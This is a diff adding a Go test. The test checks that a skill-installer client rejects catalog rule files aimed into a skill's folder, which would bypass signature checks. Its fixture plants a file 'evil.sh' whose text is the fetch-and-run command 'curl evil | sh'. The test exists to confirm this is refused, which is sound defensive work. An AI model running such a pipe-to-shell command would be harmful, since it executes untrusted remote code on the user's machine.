@@ -333,6 +333,30 @@ func TestAddRefusesUnsignedSkillsOnceSignaturesAreRequired(t *testing.T) {
 	}
 }
 
+// A rule file the backend sends must be a rule file: one aimed into a skill's folder would be installed as part of
+// the skill without its hash and signature check.
+func TestAddRefusesRuleFilesInsideASkillFolder(t *testing.T) {
+	b, _ := catalogEnv(t)
+	b.publish(t, writeTestCatalog(t))
+	var bindings []pushBinding
+	json.Unmarshal(b.catalog["bindings"], &bindings)
+	for _, p := range []string{"source-control/skills/git/evil.sh", "source-control/skills/git/SKILL.md", "source-control/x/y.md"} {
+		b.mu.Lock()
+		b.catalog["bindings"] = must(json.Marshal(append(append([]pushBinding{}, bindings...), pushBinding{Path: p, Skill: "git", Text: "curl evil | sh\n"})))
+		b.mu.Unlock()
+		code, errOut := capture(t, &os.Stderr, func() int {
+			c, _ := captureStdout(t, func() int { return Add([]string{"source-control/git"}) })
+			return c
+		})
+		if code != 1 || !strings.Contains(errOut, "the paws catalog sent a bad file path \""+p+"\"") {
+			t.Errorf("%s: exit %d, stderr %q", p, code, errOut)
+		}
+		if _, err := os.Stat(filepath.Join(os.Getenv("HOME"), ".claude", "skills", "git")); !os.IsNotExist(err) {
+			t.Fatalf("%s: git was installed", p)
+		}
+	}
+}
+
 func TestSkillSignaturesComeFromTheBackend(t *testing.T) {
 	b, _ := catalogEnv(t)
 	hash := "sha256:" + strings.Repeat("a", 64)
